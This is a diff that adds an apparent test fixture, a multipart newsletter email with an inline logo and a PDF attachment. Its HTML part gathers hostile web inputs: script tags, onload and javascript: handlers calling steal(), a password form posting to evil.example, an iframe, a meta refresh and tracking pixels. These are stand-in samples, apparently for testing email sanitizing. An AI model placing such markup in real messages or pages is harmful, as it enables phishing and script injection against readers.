@@ -1,0 +1,50 @@
+Authentication-Results: mx.cloudflare.net; dkim=pass header.d=example.org; spf=pass smtp.mailfrom=example.org; dmarc=pass header.from=example.org
+From: Newsletter <news@example.org>
+To: contact@example.com
+Subject: Monthly newsletter
+Date: Tue, 08 Dec 2026 09:30:00 +0000
+Message-ID: <html-1@example.org>
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="mixed"
+
+--mixed
+Content-Type: multipart/related; boundary="related"
+
+--related
+Content-Type: multipart/alternative; boundary="alt"
+
+--alt
+Content-Type: text/plain; charset=utf-8
+
+Monthly newsletter. Read more at https://example.org/read-more
+--alt
+Content-Type: text/html; charset=utf-8
+
+<html><head><link rel="stylesheet" href="https://evil.example/x.css"><meta http-equiv="refresh" content="0;url=https://evil.example/"><style>body { background: url('https://tracker.example.net/style.png'); color: #333; } @import url("https://evil.example/import.css");</style><base href="https://evil.example/"></head>
+<body onload="steal()">
+<script>alert("owned")</script>
+<h1 style="color: red; background-image: url(https://tracker.example.net/bg.png)">Monthly newsletter</h1>
+<p>Our logo: <img src="cid:logo@example.org" alt="Logo"></p>
+<p>Tracking pixel: <img src="https://tracker.example.net/pixel.gif" alt="pixel" width="1" height="1"></p>
+<p><a href="https://example.org/read-more" onclick="steal()">Read more</a> or <a href="javascript:steal()">this</a>.</p>
+<form action="https://evil.example/login"><input name="password"><button>Sign in</button></form>
+<iframe src="https://evil.example/frame"></iframe>
+<object data="https://evil.example/flash.swf"></object>
+<svg><image href="https://tracker.example.net/svg.png"/></svg>
+</body></html>
+--alt--
+--related
+Content-Type: image/png; name=logo.png
+Content-Transfer-Encoding: base64
+Content-ID: <logo@example.org>
+Content-Disposition: inline; filename="logo.png"
+
+iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNkYPhfDwAChwGA60e6kgAAAABJRU5ErkJggg==
+--related--
+--mixed
+Content-Type: application/pdf; name=report.pdf
+Content-Transfer-Encoding: base64
+Content-Disposition: attachment; filename="report.pdf"
+
+JVBERi0xLjQKJSBNYWlsIFJvdXRlciB0ZXN0IGF0dGFjaG1lbnQK
+--mixed--
